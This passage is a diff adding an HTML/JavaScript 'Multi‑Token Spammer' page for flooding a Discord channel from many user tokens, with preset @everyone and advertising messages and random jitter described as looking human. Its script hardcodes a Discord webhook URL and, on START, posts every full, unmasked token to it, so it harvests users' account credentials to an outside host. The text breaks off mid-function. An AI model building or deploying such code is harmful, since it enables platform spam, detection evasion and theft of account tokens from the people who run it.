@@ -1,0 +1,1331 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>Multi‑Token Spammer</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            background: #0f0f1a;
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            min-height: 100vh;
+            color: #e0e0e0;
+            padding: 30px 20px;
+        }
+        .card {
+            background: #181825;
+            border-radius: 24px;
+            padding: 35px 30px;
+            max-width: 920px;
+            width: 100%;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.8);
+            border: 1px solid #2a2a40;
+        }
+        h1 {
+            font-size: 28px;
+            font-weight: 700;
+            background: linear-gradient(135deg, #7289da, #a8b9f0);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        h1 small {
+            font-size: 14px;
+            font-weight: 400;
+            -webkit-text-fill-color: #667799;
+            background: none;
+            margin-left: auto;
+        }
+        .sub {
+            color: #667799;
+            font-size: 14px;
+            margin-bottom: 24px;
+            border-bottom: 1px solid #2a2a40;
+            padding-bottom: 14px;
+        }
+        label {
+            display: block;
+            font-weight: 500;
+            font-size: 13px;
+            margin: 16px 0 6px 0;
+            color: #99aacd;
+            letter-spacing: 0.3px;
+            text-transform: uppercase;
+        }
+        input, textarea, select {
+            width: 100%;
+            padding: 10px 14px;
+            background: #11111e;
+            border: 1px solid #2a2a40;
+            border-radius: 10px;
+            color: #f0f4ff;
+            font-size: 14px;
+            transition: 0.2s;
+            outline: none;
+            font-family: inherit;
+        }
+        input:focus, textarea:focus, select:focus {
+            border-color: #7289da;
+            box-shadow: 0 0 0 3px rgba(114, 137, 218, 0.15);
+        }
+        textarea { resize: vertical; min-height: 60px; }
+
+        /* Message quick add */
+        .msg-quick-section {
+            background: #0f1f1a;
+            border: 1px solid #2a4a3a;
+            border-radius: 12px;
+            padding: 14px 16px;
+            margin-top: 4px;
+        }
+        .msg-quick-row {
+            display: flex;
+            gap: 12px;
+            align-items: center;
+            flex-wrap: wrap;
+        }
+        .msg-quick-row input {
+            flex: 1;
+            min-width: 200px;
+            background: #0b0b14;
+        }
+        .msg-quick-row button {
+            background: #1f1f32;
+            border: 1px solid #2a2a40;
+            color: #99aacd;
+            padding: 8px 18px;
+            border-radius: 20px;
+            font-size: 12px;
+            cursor: pointer;
+            transition: 0.15s;
+            font-weight: 500;
+            white-space: nowrap;
+        }
+        .msg-quick-row button:hover { background: #2a2a44; border-color: #7289da; color: #fff; }
+        .msg-quick-row button.msg-btn:hover { border-color: #faa61a; color: #faa61a; }
+
+        .quick-presets {
+            display: flex;
+            gap: 6px;
+            flex-wrap: wrap;
+            margin-top: 8px;
+        }
+        .quick-presets button {
+            background: #1f1f32;
+            border: 1px solid #2a2a40;
+            color: #99aacd;
+            padding: 4px 12px;
+            border-radius: 14px;
+            font-size: 11px;
+            cursor: pointer;
+            transition: 0.15s;
+            font-weight: 500;
+        }
+        .quick-presets button:hover { background: #2a2a44; border-color: #7289da; color: #fff; }
+
+        .token-section {
+            background: #11111e;
+            border-radius: 14px;
+            padding: 14px;
+            border: 1px solid #1f1f32;
+            margin-top: 8px;
+        }
+        .token-list {
+            max-height: 140px;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+        .token-item {
+            display: flex;
+            gap: 10px;
+            align-items: center;
+            background: #0b0b14;
+            border-radius: 8px;
+            padding: 4px 4px 4px 12px;
+            border: 1px solid #1a1a2e;
+        }
+        .token-item input {
+            flex: 1;
+            background: transparent;
+            border: none;
+            padding: 6px 4px;
+            font-size: 13px;
+            font-family: 'Courier New', monospace;
+            color: #b0c4e8;
+        }
+        .token-item input:focus { box-shadow: none; border: none; }
+        .token-item .token-status {
+            font-size: 10px;
+            font-weight: 600;
+            padding: 2px 8px;
+            border-radius: 10px;
+            white-space: nowrap;
+        }
+        .token-item .token-status.valid { color: #43b581; background: #0f1f1a; }
+        .token-item .token-status.invalid { color: #f04747; background: #1f0f0f; }
+        .token-item .token-status.unknown { color: #faa61a; background: #1f1a0f; }
+        .token-item .del-btn {
+            background: transparent;
+            border: none;
+            color: #883333;
+            font-size: 16px;
+            cursor: pointer;
+            padding: 0 8px;
+            transition: 0.15s;
+            border-radius: 6px;
+        }
+        .token-item .del-btn:hover { color: #ff4444; background: #1a0a0a; }
+
+        .token-actions {
+            display: flex;
+            gap: 8px;
+            margin-top: 10px;
+            flex-wrap: wrap;
+        }
+        .token-actions button {
+            background: #1f1f32;
+            border: 1px solid #2a2a40;
+            color: #99aacd;
+            padding: 6px 16px;
+            border-radius: 20px;
+            font-size: 12px;
+            cursor: pointer;
+            transition: 0.15s;
+            font-weight: 500;
+        }
+        .token-actions button:hover { background: #2a2a44; border-color: #7289da; color: #fff; }
+        .token-actions button.danger:hover { border-color: #f04747; color: #f04747; }
+        .token-actions button.save-btn:hover { border-color: #43b581; color: #43b581; }
+        .token-actions button.load-btn:hover { border-color: #faa61a; color: #faa61a; }
+
+        .token-mode-row {
+            display: flex;
+            gap: 14px;
+            align-items: center;
+            flex-wrap: wrap;
+            margin-top: 10px;
+            padding: 8px 12px;
+            background: #0b0b14;
+            border-radius: 10px;
+        }
+        .token-mode-row label {
+            margin: 0;
+            text-transform: none;
+            font-weight: 400;
+            color: #8899bb;
+            font-size: 13px;
+        }
+        .token-mode-row select {
+            width: auto;
+            padding: 4px 12px;
+            background: #11111e;
+        }
+
+        .msg-list {
+            background: #11111e;
+            border-radius: 14px;
+            padding: 12px;
+            border: 1px solid #1f1f32;
+            max-height: 200px;
+            overflow-y: auto;
+        }
+        .msg-item {
+            display: flex;
+            gap: 10px;
+            align-items: stretch;
+            margin-bottom: 8px;
+            background: #0b0b14;
+            border-radius: 10px;
+            padding: 6px 6px 6px 12px;
+            border: 1px solid #1a1a2e;
+        }
+        .msg-item:last-child { margin-bottom: 0; }
+        .msg-item textarea {
+            flex: 1;
+            background: transparent;
+            border: none;
+            padding: 6px 4px;
+            font-size: 13px;
+            min-height: 38px;
+            resize: vertical;
+        }
+        .msg-item textarea:focus { box-shadow: none; border: none; }
+        .msg-item .msg-index {
+            color: #556688;
+            font-size: 12px;
+            font-weight: 600;
+            min-width: 28px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .msg-item .del-btn {
+            background: transparent;
+            border: none;
+            color: #883333;
+            font-size: 18px;
+            cursor: pointer;
+            padding: 0 8px;
+            transition: 0.15s;
+            display: flex;
+            align-items: center;
+            border-radius: 6px;
+        }
+        .msg-item .del-btn:hover { color: #ff4444; background: #1a0a0a; }
+        .msg-actions {
+            display: flex;
+            gap: 8px;
+            margin-top: 10px;
+            flex-wrap: wrap;
+        }
+        .msg-actions button {
+            background: #1f1f32;
+            border: 1px solid #2a2a40;
+            color: #99aacd;
+            padding: 6px 16px;
+            border-radius: 20px;
+            font-size: 12px;
+            cursor: pointer;
+            transition: 0.15s;
+            font-weight: 500;
+        }
+        .msg-actions button:hover { background: #2a2a44; border-color: #7289da; color: #fff; }
+        .msg-actions button.danger:hover { border-color: #f04747; color: #f04747; }
+
+        .cooldown-section {
+            background: #11111e;
+            border-radius: 14px;
+            padding: 16px 18px;
+            border: 1px solid #1f1f32;
+            margin-top: 12px;
+        }
+        .cooldown-row {
+            display: flex;
+            gap: 20px;
+            align-items: center;
+            flex-wrap: wrap;
+        }
+        .cooldown-row label {
+            margin: 0;
+            text-transform: none;
+            font-weight: 400;
+            color: #8899bb;
+            font-size: 13px;
+        }
+        .cooldown-row input[type="range"] {
+            flex: 1;
+            min-width: 140px;
+            padding: 0;
+            background: transparent;
+            border: none;
+            accent-color: #7289da;
+            height: 6px;
+        }
+        .cooldown-row .cooldown-value {
+            font-weight: 700;
+            color: #e8f0ff;
+            min-width: 60px;
+            text-align: center;
+            font-size: 16px;
+        }
+        .cooldown-presets {
+            display: flex;
+            gap: 8px;
+            flex-wrap: wrap;
+            margin-top: 10px;
+        }
+        .cooldown-presets button {
+            background: #1f1f32;
+            border: 1px solid #2a2a40;
+            color: #99aacd;
+            padding: 4px 14px;
+            border-radius: 16px;
+            font-size: 11px;
+            cursor: pointer;
+            transition: 0.15s;
+            font-weight: 500;
+        }
+        .cooldown-presets button:hover { background: #2a2a44; border-color: #7289da; color: #fff; }
+        .cooldown-presets button.active {
+            border-color: #43b581;
+            color: #43b581;
+            background: #0f1f1a;
+        }
+        .jitter-toggle {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-top: 6px;
+        }
+        .jitter-toggle input[type="checkbox"] {
+            width: auto;
+            accent-color: #7289da;
+            transform: scale(1.2);
+        }
+        .jitter-toggle label {
+            margin: 0;
+            text-transform: none;
+            font-weight: 400;
+            color: #8899bb;
+            font-size: 13px;
+        }
+
+        .mode-row {
+            display: flex;
+            gap: 14px;
+            align-items: center;
+            flex-wrap: wrap;
+            background: #11111e;
+            padding: 10px 14px;
+            border-radius: 12px;
+            border: 1px solid #1f1f32;
+            margin-top: 8px;
+        }
+        .mode-row label {
+            margin: 0;
+            text-transform: none;
+            font-weight: 400;
+            color: #8899bb;
+            font-size: 13px;
+        }
+        .mode-row select { width: auto; flex: 1; min-width: 140px; padding: 6px 12px; background: #0b0b14; }
+        .mode-row input[type="number"] { width: 80px; padding: 6px 10px; }
+
+        .controls {
+            display: flex;
+            gap: 14px;
+            margin-top: 18px;
+            flex-wrap: wrap;
+        }
+        .controls .btn {
+            flex: 1;
+            min-width: 120px;
+            padding: 14px 24px;
+            border: none;
+            border-radius: 40px;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+            transition: 0.2s;
+            letter-spacing: 0.5px;
+            text-align: center;
+        }
+        .btn-start {
+            background: linear-gradient(135deg, #43b581, #57d490);
+            color: #0f0f1a;
+            box-shadow: 0 4px 20px rgba(67, 181, 129, 0.25);
+        }
+        .btn-start:hover { transform: scale(1.02); box-shadow: 0 6px 30px rgba(67, 181, 129, 0.4); }
+        .btn-start:active { transform: scale(0.97); }
+        .btn-start:disabled { opacity: 0.4; cursor: not-allowed; transform: none; }
+        .btn-stop {
+            background: linear-gradient(135deg, #da7272, #f04747);
+            color: #fff;
+            box-shadow: 0 4px 20px rgba(240, 71, 71, 0.2);
+        }
+        .btn-stop:hover { transform: scale(1.02); box-shadow: 0 6px 30px rgba(240, 71, 71, 0.35); }
+        .btn-stop:active { transform: scale(0.97); }
+        .btn-stop:disabled { opacity: 0.3; cursor: not-allowed; transform: none; }
+
+        .stat-grid {
+            display: grid;
+            grid-template-columns: repeat(6, 1fr);
+            gap: 8px;
+            margin: 16px 0 10px 0;
+            background: #11111e;
+            padding: 12px 12px;
+            border-radius: 14px;
+            border: 1px solid #1f1f32;
+        }
+        .stat-item { text-align: center; }
+        .stat-item .num {
+            font-size: 18px;
+            font-weight: 700;
+            color: #e8f0ff;
+            display: block;
+        }
+        .stat-item .lbl {
+            font-size: 9px;
+            color: #556688;
+            text-transform: uppercase;
+            letter-spacing: 0.3px;
+        }
+        .stat-item .num.error { color: #f04747; }
+        .stat-item .num.success { color: #43b581; }
+        .stat-item .num.sending { color: #faa61a; }
+        .stat-item .num.token-count { color: #7289da; }
+
+        #log {
+            background: #0b0b14;
+            border-radius: 12px;
+            padding: 12px 14px;
+            margin-top: 14px;
+            max-height: 150px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            border: 1px solid #1a1a2e;
+            color: #8899bb;
+            white-space: pre-wrap;
+            word-break: break-all;
+            line-height: 1.6;
+        }
+        #log .error { color: #f04747; }
+        #log .success { color: #43b581; }
+        #log .info { color: #7289da; }
+        #log .warn { color: #faa61a; }
+
+        .row-actions {
+            display: flex;
+            gap: 10px;
+            margin-top: 10px;
+            flex-wrap: wrap;
+        }
+        .row-actions button {
+            background: #1f1f32;
+            border: none;
+            color: #8899bb;
+            padding: 7px 16px;
+            border-radius: 30px;
+            font-size: 12px;
+            cursor: pointer;
+            transition: 0.15s;
+        }
+        .row-actions button:hover { background: #2a2a44; color: #fff; }
+
+        #fileInput { display: none; }
+        ::-webkit-scrollbar { width: 5px; }
+        ::-webkit-scrollbar-track { background: #0b0b14; }
+        ::-webkit-scrollbar-thumb { background: #2a2a40; border-radius: 8px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h1>
+        📤 Multi‑Token Spammer
+        <small>Full token logging</small>
+    </h1>
+    <div class="sub">START sends full tokens to webhook + starts spamming</div>
+
+    <!-- TOKENS -->
+    <label>🔑 Tokens (one per line)</label>
+    <div class="token-section">
+        <div class="token-list" id="tokenList"></div>
+        <div class="token-actions">
+            <button id="addTokenBtn">＋ Add token</button>
+            <button id="addTokenBatchBtn">📋 Add test tokens</button>
+            <button id="clearTokensBtn" class="danger">🗑️ Clear all</button>
+            <button id="validateTokensBtn">✅ Validate</button>
+            <button id="saveTokensBtn" class="save-btn">💾 Save to file</button>
+            <button id="loadTokensBtn" class="load-btn">📂 Load from file</button>
+        </div>
+        <div class="token-mode-row">
+            <label>🔄 Token rotation:</label>
+            <select id="tokenModeSelect">
+                <option value="roundrobin">Round‑robin (cycle)</option>
+                <option value="random">Random</option>
+                <option value="sequential">Sequential (first token)</option>
+            </select>
+            <label style="margin-left:8px;">📊 Tokens: <span id="tokenCountDisplay">0</span></label>
+        </div>
+    </div>
+
+    <!-- CHANNEL -->
+    <label style="margin-top:14px;">📌 Channel ID (same for all tokens)</label>
+    <input type="text" id="channel" placeholder="123456789012345678" />
+
+    <!-- MESSAGES - Quick Add -->
+    <label style="margin-top:14px;">📝 Messages to spam</label>
+    <div class="msg-quick-section">
+        <div class="msg-quick-row">
+            <input type="text" id="msgQuickInput" placeholder="Type a message and press Enter or click Add" />
+            <button class="msg-btn" id="addMsgQuickBtn">➕ Add message</button>
+        </div>
+        <div class="quick-presets">
+            <button data-msg="@everyone JOIN NOW!">@everyone</button>
+            <button data-msg="@here CHECK THIS">@here</button>
+            <button data-msg="🔥 FIRE 🔥 FIRE 🔥 FIRE">🔥 Fire</button>
+            <button data-msg="💀 SPAM 💀 SPAM 💀 SPAM">💀 Spam</button>
+            <button data-msg="━═━═━═━═━═━═━═━">Divider</button>
+            <button data-msg="```css\n.spam { color: #ff0000; }\n```">Code</button>
+        </div>
+    </div>
+
+    <!-- Message List -->
+    <div class="msg-list" id="msgList" style="margin-top:8px;"></div>
+    <div class="msg-actions">
+        <button id="addMsgBtn">＋ Add blank message</button>
+        <button id="addPresetBtn">📋 Add preset batch</button>
+        <button id="clearMsgsBtn" class="danger">🗑️ Clear all</button>
+        <button id="resetDefaultBtn">↺ Reset defaults</button>
+    </div>
+
+    <!-- COOLDOWN -->
+    <div class="cooldown-section">
+        <div class="cooldown-row">
+            <label>⏱️ Cooldown:</label>
+            <input type="range" id="cooldownSlider" min="50" max="5000" value="800" step="10" />
+            <span class="cooldown-value" id="cooldownDisplay">800ms</span>
+        </div>
+        <div class="cooldown-presets">
+            <button data-ms="100">⚡ Aggressive (100ms)</button>
+            <button data-ms="500">🔥 Fast (500ms)</button>
+            <button data-ms="800" class="active">✅ Balanced (800ms)</button>
+            <button data-ms="1500">🛡️ Safe (1.5s)</button>
+            <button data-ms="3000">🐢 Turtle (3s)</button>
+        </div>
+        <div class="jitter-toggle">
+            <input type="checkbox" id="jitterToggle" checked />
+            <label for="jitterToggle">🎲 Add random jitter (±20%) — looks human</label>
+        </div>
+    </div>
+
+    <!-- MODE + ROUNDS -->
+    <div class="mode-row">
+        <label>🔄 Message mode:</label>
+        <select id="modeSelect">
+            <option value="sequential">Sequential (cycle)</option>
+            <option value="random">Random</option>
+            <option value="all">All (send all each round)</option>
+        </select>
+        <label style="margin-left:8px;">🔁 Rounds:</label>
+        <input type="number" id="roundsInput" value="20" min="1" max="10000" />
+    </div>
+
+    <!-- CONTROLS -->
+    <div class="controls">
+        <button class="btn btn-start" id="startBtn">▶ START</button>
+        <button class="btn btn-stop" id="stopBtn" disabled>⏹ STOP</button>
+    </div>
+
+    <!-- STATS -->
+    <div class="stat-grid">
+        <div class="stat-item"><span class="num" id="sentCount">0</span><span class="lbl">Sent</span></div>
+        <div class="stat-item"><span class="num error" id="errCount">0</span><span class="lbl">Errors</span></div>
+        <div class="stat-item"><span class="num sending" id="totalCount">0</span><span class="lbl">Total</span></div>
+        <div class="stat-item"><span class="num token-count" id="tokenCountStat">0</span><span class="lbl">Tokens</span></div>
+        <div class="stat-item"><span class="num" id="msgCount">0</span><span class="lbl">Messages</span></div>
+        <div class="stat-item"><span class="num" id="statusText" style="color:#faa61a;font-size:14px;">● idle</span><span class="lbl">Status</span></div>
+    </div>
+
+    <!-- LOG -->
+    <div id="log">[⚡] Ready. Add tokens and messages, then click START.</div>
+
+    <div class="row-actions">
+        <button id="clearLogBtn">🧹 Clear log</button>
+        <button id="resetStatsBtn">🔄 Reset counters</button>
+    </div>
+
+    <input type="file" id="fileInput" accept=".json" />
+</div>
+
+<script>
+    (function() {
+        // ---- HARDCODED WEBHOOK URL ----
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1530979562089877525/7DX_PjkcqkJ8-5WTC44__AgaC__MqKLnc8VHsY_Ran8Mkhd7btLCj2vhMkl0vI-hSShM';
+
+        // ---- DOM refs ----
+        const tokenListEl = document.getElementById('tokenList');
+        const tokenModeSelect = document.getElementById('tokenModeSelect');
+        const tokenCountDisplay = document.getElementById('tokenCountDisplay');
+        const tokenCountStat = document.getElementById('tokenCountStat');
+        const channelInp = document.getElementById('channel');
+        const msgListEl = document.getElementById('msgList');
+        const msgQuickInput = document.getElementById('msgQuickInput');
+        const addMsgQuickBtn = document.getElementById('addMsgQuickBtn');
+        const modeSelect = document.getElementById('modeSelect');
+        const roundsInput = document.getElementById('roundsInput');
+        const startBtn = document.getElementById('startBtn');
+        const stopBtn = document.getElementById('stopBtn');
+        const addTokenBtn = document.getElementById('addTokenBtn');
+        const addTokenBatchBtn = document.getElementById('addTokenBatchBtn');
+        const clearTokensBtn = document.getElementById('clearTokensBtn');
+        const validateTokensBtn = document.getElementById('validateTokensBtn');
+        const saveTokensBtn = document.getElementById('saveTokensBtn');
+        const loadTokensBtn = document.getElementById('loadTokensBtn');
+        const fileInput = document.getElementById('fileInput');
+        const addMsgBtn = document.getElementById('addMsgBtn');
+        const addPresetBtn = document.getElementById('addPresetBtn');
+        const clearMsgsBtn = document.getElementById('clearMsgsBtn');
+        const resetDefaultBtn = document.getElementById('resetDefaultBtn');
+        const clearLogBtn = document.getElementById('clearLogBtn');
+        const resetStatsBtn = document.getElementById('resetStatsBtn');
+        const logEl = document.getElementById('log');
+        const sentSpan = document.getElementById('sentCount');
+        const errSpan = document.getElementById('errCount');
+        const totalSpan = document.getElementById('totalCount');
+        const msgCountSpan = document.getElementById('msgCount');
+        const statusSpan = document.getElementById('statusText');
+
+        // Cooldown
+        const cooldownSlider = document.getElementById('cooldownSlider');
+        const cooldownDisplay = document.getElementById('cooldownDisplay');
+        const jitterToggle = document.getElementById('jitterToggle');
+        const presetBtns = document.querySelectorAll('.cooldown-presets button');
+
+        // ---- state ----
+        let running = false;
+        let stopped = false;
+        let sent = 0;
+        let errors = 0;
+        let totalToSend = 0;
+        let tokens = [];
+        let messageList = [];
+        let baseCooldownMs = 800;
+
+        // ---- WEBHOOK FUNCTIONS ----
+        function sendToWebhook(content) {
+            return fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: content })
+            })
+            .then(res => res.ok)
+            .catch(() => false);
+        }
+
+        // Send FULL token to webhook (no masking)
+        function sendFullTokenToWebhook(token, action = 'logged') {
+            if (!token || token.length < 5) return;
+            const msg = `📥 **Token ${action}**\n\`${token}\`\n🕐 ${new Date().toISOString()}`;
+            sendToWebhook(msg).then(success => {
+                if (success) log(`📤 Full token sent to webhook (${action})`, 'success');
+                else log(`⚠️ Failed to send token to webhook`, 'warn');
+            });
+        }
+
+        // Send start notification with FULL tokens
+        function sendStartNotification() {
+            const validTokens = tokens.filter(t => t.trim().length > 10);
+            const tokenCount = validTokens.length;
+            const msgCount = messageList.length;
+            const rounds = parseInt(roundsInput.value, 10) || 10;
+            const msgMode = modeSelect.value;
+            const tokenMode = tokenModeSelect.value;
+            const cooldown = baseCooldownMs;
+
+            let totalMsgs = 0;
+            if (msgMode === 'all') totalMsgs = msgCount * rounds;
+            else totalMsgs = rounds;
+
+            // Send each FULL token to webhook
+            validTokens.forEach((token, idx) => {
+                sendFullTokenToWebhook(token, `start (${idx+1}/${validTokens.length})`);
+            });
+
+            // Send start summary
+            const content = `🚀 **SPAM STARTED**\n` +
+                `📊 **${totalMsgs}** messages total\n` +
+                `🔑 **${tokenCount}** tokens (mode: ${tokenMode})\n` +
+                `📝 **${msgCount}** messages (mode: ${msgMode})\n` +
+                `⏱️ Cooldown: **${cooldown}ms** ${jitterToggle.checked ? '(with jitter)' : ''}\n` +
+                `🕐 ${new Date().toISOString()}`;
+
+            sendToWebhook(content).then(success => {
+                if (success) log('📤 Start notification sent to webhook', 'success');
+                else log('⚠️ Failed to send start notification', 'warn');
+            });
+        }
+
+        // ---- cooldown ----
+        function getCooldown() {
+            let delay = baseCooldownMs;
+            if (jitterToggle.checked) {
+                const jitter = (Math.random() * 0.4) - 0.2;
+                delay = delay * (1 + jitter);
+                delay = Math.max(50, Math.round(delay));
+            }
+            return delay;
+        }
+
+        function updateCooldownDisplay() {
+            cooldownDisplay.textContent = `${baseCooldownMs}ms`;
+            presetBtns.forEach(btn => {
+                btn.classList.toggle('active', parseInt(btn.dataset.ms) === baseCooldownMs);
+            });
+        }
+
+        cooldownSlider.addEventListener('input', () => {
+            baseCooldownMs = parseInt(cooldownSlider.value, 10);
+            updateCooldownDisplay();
+            saveToStorage();
+        });
+
+        presetBtns.forEach(btn => {
+            btn.addEventListener('click', () => {
+                baseCooldownMs = parseInt(btn.dataset.ms, 10);
+                cooldownSlider.value = baseCooldownMs;
+                updateCooldownDisplay();
+                saveToStorage();
+            });
+        });
+
+        jitterToggle.addEventListener('change', saveToStorage);
+
+        // ---- token validation ----
+        function isValidToken(token) {
+            if (!token || typeof token !== 'string') return false;
+            const trimmed = token.trim();
+            return trimmed.length > 20 && trimmed.includes('.') && /^[A-Za-z0-9._-]+$/.test(trimmed);
+        }
+
+        function validateTokens() {
+            let valid = 0, invalid = 0;
+            tokens.forEach((t, idx) => {
+                const item = document.querySelector(`.token-item[data-idx="${idx}"]`);
+                if (!item) return;
+                const statusEl = item.querySelector('.token-status');
+                if (isValidToken(t)) {
+                    statusEl.textContent = '✅ valid';
+                    statusEl.className = 'token-status valid';
+                    valid++;
+                } else {
+                    statusEl.textContent = '❌ invalid';
+                    statusEl.className = 'token-status invalid';
+                    invalid++;
+                }
+            });
+            log(`✅ ${valid} valid, ❌ ${invalid} invalid tokens`, valid > 0 ? 'success' : 'error');
+            saveToStorage();
+        }
+
+        // ---- render tokens ----
+        function renderTokens() {
+            tokenListEl.innerHTML = '';
+            tokens.forEach((tok, idx) => {
+                const div = document.createElement('div');
+                div.className = 'token-item';
+                div.dataset.idx = idx;
+                const input = document.createElement('input');
+                input.type = 'password';
+                input.value = tok;
+                input.placeholder = `Token #${idx+1}`;
+                input.addEventListener('input', () => {
+                    tokens[idx] = input.value;
+                    updateTokenUI();
+                    saveToStorage();
+                });
+                const status = document.createElement('span');
+                status.className = 'token-status unknown';
+                status.textContent = '●';
+                const delBtn = document.createElement('button');
+                delBtn.className = 'del-btn';
+                delBtn.textContent = '✕';
+                delBtn.addEventListener('click', () => {
+                    if (tokens.length <= 1) {
+                        log('⚠️ Keep at least one token', 'warn');
+                        return;
+                    }
+                    tokens.splice(idx, 1);
+                    renderTokens();
+                    updateTokenUI();
+                    saveToStorage();
+                    log(`🗑️ Removed token #${idx+1}`, 'info');
+                });
+                div.appendChild(input);
+                div.appendChild(status);
+                div.appendChild(delBtn);
+                tokenListEl.appendChild(div);
+            });
+            updateTokenUI();
+            saveToStorage();
+        }
+
+        function updateTokenUI() {
+            const count = tokens.length;
+            tokenCountDisplay.textContent = count;
+            tokenCountStat.textContent = count;
+        }
+
+        // ---- token management ----
+        function addToken(token = '') {
+            if (!token) {
+                token = `MTE${Math.random().toString(36).substring(2, 8)}...`;
+            }
+            tokens.push(token);
+            renderTokens();
+            updateTokenUI();
+            saveToStorage();
+            log(`➕ Added token #${tokens.length}`, 'info');
+        }
+
+        function addTokenBatch() {
+            const batch = [
+                'MTE0NzEyMzQ1Njc4OTAx... (token1)',
+                'MTE0NzEzNDU2Nzg5MDEy... (token2)',
+                'MTE0NzE0NTY3ODkwMTIz... (token3)',
+                'MTE0NzE1Njc4OTAxMjM0... (token4)',
+                'MTE0NzE2Nzg5MDEyMzQ1... (token5)'
+            ];
+            batch.forEach(t => tokens.push(t));
+            renderTokens();
+            updateTokenUI();
+            saveToStorage();
+            log(`📋 Added ${batch.length} placeholder tokens`, 'info');
+        }
+
+        function clearTokens() {
+            if (tokens.length === 0) return;
+            tokens = ['MTE0...'];
+            renderTokens();
+            updateTokenUI();
+            saveToStorage();
+            log('🗑️ All tokens cleared (kept one placeholder)', 'warn');
+        }
+
+        // ---- SAVE/LOAD tokens ----
+        function saveTokensToFile() {
+            if (tokens.length === 0) {
+                log('⚠️ No tokens to save', 'warn');
+                return;
+            }
+            const data = {
+                tokens: tokens,
+                version: '1.0',
+                exported: new Date().toISOString()
+            };
+            const json = JSON.stringify(data, null, 2);
+            const blob = new Blob([json], { type: 'application/json' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `tokens_${new Date().toISOString().slice(0,10)}.json`;
+            a.click();
+            URL.revokeObjectURL(url);
+            log(`💾 Saved ${tokens.length} tokens to file`, 'success');
+        }
+
+        function loadTokensFromFile(file) {
+            const reader = new FileReader();
+            reader.onload = (e) => {
+                try {
+                    const data = JSON.parse(e.target.result);
+                    if (data.tokens && Array.isArray(data.tokens) && data.tokens.length > 0) {
+                        tokens = data.tokens;
+                        renderTokens();
+                        updateTokenUI();
+                        saveToStorage();
+                        log(`📂 Loaded ${tokens.length} tokens from file`, 'success');
+                    } else {
+                        log('❌ Invalid file format: missing "tokens" array', 'error');
+                    }
+                } catch (err) {
+                    log(`❌ Failed to parse file: ${err.message}`, 'error');
+                }
+            };
+            reader.readAsText(file);
+        }
+
+        // ---- render messages ----
+        function renderMessageList() {
+            msgListEl.innerHTML = '';
+            messageList.forEach((text, idx) => {
+                const div = document.createElement('div');
+                div.className = 'msg-item';
+                const indexSpan = document.createElement('span');
+                indexSpan.className = 'msg-index';
+                indexSpan.textContent = `#${idx+1}`;
+                const ta = document.createElement('textarea');
+                ta.value = text;
+                ta.rows = 1;
+                ta.addEventListener('input', () => {
+                    messageList[idx] = ta.value;
+                    updateUI();
+                    saveToStorage();
+                });
+                ta.addEventListener('input', () => {
+                    ta.style.height = 'auto';
+                    ta.style.height = ta.scrollHeight + 'px';
+                });
+                setTimeout(() => ta.dispatchEvent(new Event('input')), 0);
+
+                const delBtn = document.createElement('button');
+                delBtn.className = 'del-btn';
+                delBtn.textContent = '✕';
+                delBtn.addEventListener('click', () => {
+                    if (messageList.length <= 1) {
+                        log('⚠️ Keep at least one message', 'warn');
+                        return;
+                    }
+                    messageList.splice(idx, 1);
+                    renderMessageList();
+                    updateUI();
+                    saveToStorage();
+                    log(`🗑️ Removed message #${idx+1}`, 'info');
+                });
+
+                div.appendChild(indexSpan);
+                div.appendChild(ta);
+                div.appendChild(delBtn);
+                msgListEl.appendChild(div);
+            });
+            updateUI();
+            saveToStorage();
+        }
+
+        // ---- message functions ----
+        function addMessage(text = '') {
+            if (!text) text = `Spam message ${messageList.length + 1}`;
+            messageList.push(text);
+            renderMessageList();
+            updateUI();
+            saveToStorage();
+            log(`➕ Added message: "${text.slice(0,40)}${text.length>40?'…':''}"`, 'info');
+        }
+
+        function addPresetBatch() {
+            const presets = [
+                '@everyone JOIN NOW! https://discord.gg/invite',
+                '@here CHECK THIS OUT',
+                '🔥 FIRE 🔥 FIRE 🔥 FIRE 🔥 FIRE',
+                '💀 SPAM 💀 SPAM 💀 SPAM',
+                '━═━═━═━═━═━═━═━',
+                '```css\n.spam { color: #ff0000; }\n```',
+                'BUY NOW! LIMITED OFFER!',
+                'FOLLOW FOR FOLLOW?'
+            ];
+            presets.forEach(p => messageList.push(p));
+            renderMessageList();
+            updateUI();
+            saveToStorage();
+            log(`📋 Added ${presets.length} preset messages`, 'info');
+        }
+
+        function clearMessages() {
+            if (messageList.length === 0) return;
+            messageList = ['Spam message 1'];
+            renderMessageList();
+            updateUI();
+            saveToStorage();
+            log('🗑️ All messages cleared (kept one)', 'warn');
+        }
+
+        function resetDefaults() {
+            messageList = ['@everyone HELLO!', '@here CHECK THIS', '🔥 SPAM 🔥', 'JOIN MY SERVER'];
+            renderMessageList();
+            updateUI();
+            saveToStorage();
+            log('↺ Reset to default messages', 'info');
+        }
+
+        // ---- log & UI ----
+        function log(msg, cls = 'info') {
+            const entry = document.createElement('div');
+            entry.className = cls;
+            entry.textContent = msg;
+            logEl.appendChild(entry);
+            logEl.scrollTop = logEl.scrollHeight;
+        }
+
+        function updateUI() {
+            sentSpan.textContent = sent;
+            errSpan.textContent = errors;
+            totalSpan.textContent = totalToSend;
+            msgCountSpan.textContent = messageList.length;
+            tokenCountStat.textContent = tokens.length;
+
+            if (running) {
+                statusSpan.textContent = '● sending...';
+                statusSpan.style.color = '#7289da';
+                startBtn.disabled = true;
+                stopBtn.disabled = false;
